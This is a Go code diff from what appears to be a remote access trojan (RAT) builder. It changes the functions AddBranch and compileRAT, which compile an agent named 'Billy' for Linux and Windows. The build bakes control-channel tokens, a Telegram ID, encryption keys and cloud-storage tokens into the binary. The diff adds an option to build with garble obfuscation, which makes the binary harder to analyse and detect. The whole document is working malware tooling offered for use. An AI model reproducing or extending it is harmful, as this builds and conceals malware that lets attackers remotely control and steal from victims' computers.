@@ -41,7 +41,7 @@ func GetBranches(storage storage.CloudStorage, branchManager *branch.Manager) ([
 	return branches, nil
 }
 
-func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, branchManager *branch.Manager, branchName string, controlChannelInfo controlChannel.ControlChannelInfo, controlChannelToken, telegramID string, proxyURL string) error {
+func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, branchManager *branch.Manager, branchName string, controlChannelInfo controlChannel.ControlChannelInfo, controlChannelToken, telegramID string, proxyURL string, obfuscateBin bool) error {
 	if err := cleanBrokenBranches(storage, branchManager); err != nil {
 		return err
 	}
@@ -79,7 +79,7 @@ func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, b
 		return err
 	}
 
-	if err := compileRAT(tmpDir, controlChannelInfo.Name, controlChannelToken, branch.Path, *encryptionKeys, storageInfo.Name, storage.GetToken()); err != nil {
+	if err := compileRAT(tmpDir, controlChannelInfo.Name, controlChannelToken, branch.Path, *encryptionKeys, storageInfo.Name, storage.GetToken(), obfuscateBin); err != nil {
 		return err
 	}
 
@@ -152,7 +152,7 @@ func generateRandomPath(length int) string {
 	return string(b)
 }
 
-func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPath string, encryptionKeys encryption.EncryptionKeys, cloudStorageName string, cloudStorageToken string) error {
+func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPath string, encryptionKeys encryption.EncryptionKeys, cloudStorageName string, cloudStorageToken string, obfuscation bool) error {
 	pkgPath := constants.AgentInjectedPath
 	outputPathLinux := filepath.Join(tmpDir, constants.BinDir, constants.AgentFileNameLinux)
 	outputPathWindows := filepath.Join(tmpDir, constants.BinDir, constants.AgentFileNameWindows)
@@ -170,11 +170,6 @@ func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPa
 		"-X '%[1]s.RawCloudStorageToken=%[7]s' ",
 		pkgPath, controlChannelName, controlChannelToken, branchPath, string(encryptionKeysJson), cloudStorageName, cloudStorageToken)
 
-	cmdWindows := exec.Command("garble", "-tiny", "-literals", "build",
-		"-ldflags", ldflags_windows,
-		"-o", outputPathWindows,
-		constants.AgentMainFile)
-
 	ldflags_linux := fmt.Sprintf("-s -w -X '%[1]s.RawControlChannelName=%[2]s' "+
 		"-X '%[1]s.RawControlChannelToken=%[3]s' "+
 		"-X '%[1]s.RawBranchPath=%[4]s' "+
@@ -183,10 +178,29 @@ func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPa
 		"-X '%[1]s.RawCloudStorageToken=%[7]s' ",
 		pkgPath, controlChannelName, controlChannelToken, branchPath, string(encryptionKeysJson), cloudStorageName, cloudStorageToken)
 
-	cmdLinux := exec.Command("garble", "-tiny", "-literals", "build",
-		"-ldflags", ldflags_linux,
-		"-o", outputPathLinux,
-		constants.AgentMainFile)
+	var cmdWindows, cmdLinux *exec.Cmd
+
+	if obfuscation {
+		cmdWindows = exec.Command("garble", "-tiny", "-literals", "build",
+			"-ldflags", ldflags_windows,
+			"-o", outputPathWindows,
+			constants.AgentMainFile)
+
+		cmdLinux = exec.Command("garble", "-tiny", "-literals", "build",
+			"-ldflags", ldflags_linux,
+			"-o", outputPathLinux,
+			constants.AgentMainFile)
+	} else {
+		cmdWindows = exec.Command("go", "build",
+			"-ldflags", ldflags_windows,
+			"-o", outputPathWindows,
+			constants.AgentMainFile)
+
+		cmdLinux = exec.Command("go", "build",
+			"-ldflags", ldflags_linux,
+			"-o", outputPathLinux,
+			constants.AgentMainFile)
+	}
 
 	cmdWindows.Env = append(os.Environ(),
 		"GOOS=windows",
@@ -199,12 +213,20 @@ func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPa
 		"CGO_ENABLED=0",
 	)
 
-	cli.InfoPrefix("Compiling Billy for linux...")
+	if obfuscation {
+		cli.InfoPrefix("Compiling Billy for linux (obfuscated)...")
+	} else {
+		cli.InfoPrefix("Compiling Billy for linux...")
+	}
 	if out, err := cmdLinux.CombinedOutput(); err != nil {
 		return fmt.Errorf("linux build failed: %v\nCompiler output:\n%s", err, string(out))
 	}
 
-	cli.InfoPrefix("Compiling Billy for windows...")
+	if obfuscation {
+		cli.InfoPrefix("Compiling Billy for windows (obfuscated)...")
+	} else {
+		cli.InfoPrefix("Compiling Billy for windows...")
+	}
 	if out, err := cmdWindows.CombinedOutput(); err != nil {
 		return fmt.Errorf("windows build failed: %v\nCompiler output:\n%s", err, string(out))
 	}
